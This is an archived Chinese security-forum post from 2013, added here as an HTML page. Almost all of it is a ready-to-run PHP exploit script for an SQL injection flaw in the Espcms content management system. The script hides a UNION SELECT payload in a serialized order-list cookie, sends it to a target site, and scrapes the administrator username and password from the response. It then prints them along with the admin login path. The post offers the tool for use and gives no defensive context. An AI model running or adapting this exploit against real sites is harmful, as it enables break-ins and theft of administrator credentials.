@@ -1,0 +1,183 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Espcms SQL Injection Exploit (解除封号危机发个exp.)</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Espcms SQL Injection Exploit (解除封号危机发个exp.)</h1>
+
+<div class="meta">
+
+作者：Desperado
+
+<br>
+
+发布时间：2013-05-01 17:14:59
+
+<br>
+
+浏览：6475
+
+&nbsp;&nbsp;
+
+评论：47
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Espcms SQL Injection Exploit (解除封号危机发个exp.)</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-05-01 17:14:59</span>
+<span class="meta_comments"><a href="articles-22630.html#comments">47</a></span>
+                        <span class="meta_author"><a href="members-profile-6085.html" title="Desperado" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Desperado</a></span>
+                        <span class="meta_eyes">6475</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">前段时间t00ls关闭的时候挖的,一直想发,前段时间一直提示来路不正确. 所以现在发个exp,分析文章网上应该都有了.<div id="code0"><pre><code class="php">&lt;?php<br>
+print_r('<br>
++-----------------------------------------------+<br>
+Espcms SQL Injection Exploit<br>
+Author: Desperado &amp;&amp; n3wf<br>
+Using The Exploit, You Can Hack The World<br>
+Code By Desperado<br>
++-----------------------------------------------+<br>
+');<br>
+if ($argc &lt; 2)<br>
+{<br>
+print_r('<br>
+<br>
+Example:<br>
+php '&nbsp;&nbsp;.$argv[0]. ' Localhost <br>
+<br>
+');<br>
+exit;<br>
+}<br>
+<br>
+error_reporting(3);<br>
+ini_set('max_execution_time',0);<br>
+$host = $argv[1];<br>
+//$cookie_file = dirname(__FILE__).'/cookie.txt';<br>
+//echo $cookie_file;<br>
+$strCookie = 'ecisp_order_list=a%3a1%3a%7bs%3a3%3a%22k23%22%3ba%3a2%3a%7bs%3a3%3a%22did%22%3bs%3a159%3a%2224)+and+1%3d2+union+select+1%2c2%2c3%2c4%2c5%2c6%2c7%2c8%2c9%2c10%2c11%2c12%2c13%2c14%2c15%2c16%2cpassword%2cusername%2c19%2c20%2c21%2c22%2c23%2c24%2c25%2c26%2c27%2c28%2c29%2c30%2c31+from+espcms_admin_member+where+1+in+(1%22%3bs%3a6%3a%22amount%22%3bi%3a1%3b%7d%7d';<br>
+$url = $host.'/index.php?ac=order&amp;at=list';<br>
+$ch = curl_init($url);<br>
+curl_setopt($ch,CURLOPT_HEADER,0);<br>
+curl_setopt($ch,CURLOPT_RETURNTRANSFER,true);<br>
+curl_setopt($ch,CURLOPT_COOKIE,$strCookie);<br>
+$response = curl_exec($ch);<br>
+curl_close($ch);<br>
+<br>
+$uregex = '/(index\.php\?ac=article&amp;at=read&amp;did=1\"&gt;)+(.*)/i';<br>
+preg_match_all($uregex, $response, $uresult);<br>
+$username = explode("&lt;", $uresult[2][0]);<br>
+$pregex = '/(&lt;td class=\"td02 center\"&gt;)+(.*)/';<br>
+preg_match_all($pregex, $response, $presult);<br>
+$password = explode("&lt;",$presult[2][0]);<br>
+<br>
+if($username[0]!='' &amp;&amp; $password[0]!='')<br>
+{<br>
+echo 'Inject Successfully,The username:'.$username[0]."\n";<br>
+echo "The password:".$password[0]."\n";<br>
+echo 'The Manager Page:'.$host.'/adminsoft'."\n";<br>
+}else{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; echo 'Sorry,This Site is not vulnerable,Inject Failed!'."\n";<br>
+}<br>
+?&gt;</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/1305011714ea58e7190bbf5491.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/1305011714ea58e7190bbf5491.png" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6085.html"><span>Desperado</span></a><span class="posts">21篇文章</span><span class="posts">195篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
